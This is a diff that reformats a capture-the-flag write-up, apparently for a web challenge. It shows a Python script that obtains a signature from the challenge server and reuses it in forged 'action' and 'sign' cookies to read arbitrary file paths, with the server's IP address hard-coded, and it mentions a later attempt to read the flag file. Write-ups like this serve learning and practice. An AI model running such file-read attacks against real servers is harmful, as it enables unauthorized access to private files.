@@ -17,9 +17,8 @@ We only got an URL that we should access as part of the challenge. Accessing tha
 
 <details>
   <summary>Python code - server(click to expand)</summary>
-<p>
-```python
 
+```python
 #! /usr/bin/env python
 #encoding=utf-8
 from flask import Flask
@@ -133,7 +132,7 @@ if __name__ == '__main__':
     app.debug = False
     app.run(host='0.0.0.0',port=80)
 ```
-</p>
+
 </details>
 
 We can notice some things by analysing the code:
@@ -168,56 +167,54 @@ We can notice some things by analysing the code:
 
 <details>
   <summary>get_file.py (click to expand)</summary>
-<p>
-    ```python
 
-    import requests
-    import sys
-    import json
+```python
+import requests
+import sys
+import json
 
-    server = 'http://139.180.128.86/'
-
-
-    def get_signature(param):
-        req_url = server + 'geneSign' + '?param=' + param
-
-        res = requests.get(req_url)
-        return res.text
+server = 'http://139.180.128.86/'
 
 
-    def get_file(path):
-        s = get_signature(path + 'read')
-        action = 'readscan'
+def get_signature(param):
+    req_url = server + 'geneSign' + '?param=' + param
 
-        cookies = {}
-        cookies['action'] = action
-        cookies['sign'] = s
-
-        request_url = server + 'De1ta?param=' + path
-        r = requests.get(request_url, cookies = cookies)
-        
-        res = json.loads(r.text)
-        if res['code'] is 200:
-            print('Request was successful')
-            return res['data']
-        else:
-            print('Request failed')
-            return None
+    res = requests.get(req_url)
+    return res.text
 
 
-    if __name__=='__main__':
-        if len(sys.argv) is not 2:
-            print('Wrong number of arguments')
-            exit(1)
-        else:
-            path = sys.argv[1]
+def get_file(path):
+    s = get_signature(path + 'read')
+    action = 'readscan'
 
-        print('Obtaining file %s' % path)
-        tmp = get_file(path)
-        print(tmp)
+    cookies = {}
+    cookies['action'] = action
+    cookies['sign'] = s
+
+    request_url = server + 'De1ta?param=' + path
+    r = requests.get(request_url, cookies = cookies)
     
+    res = json.loads(r.text)
+    if res['code'] is 200:
+        print('Request was successful')
+        return res['data']
+    else:
+        print('Request failed')
+        return None
+
+
+if __name__=='__main__':
+    if len(sys.argv) is not 2:
+        print('Wrong number of arguments')
+        exit(1)
+    else:
+        path = sys.argv[1]
+
+    print('Obtaining file %s' % path)
+    tmp = get_file(path)
+    print(tmp)
 ```
-</p>
+
 </details>
 
 * Next, I tried to obtain the `./flag` file without success so I assumed that need a full path for that
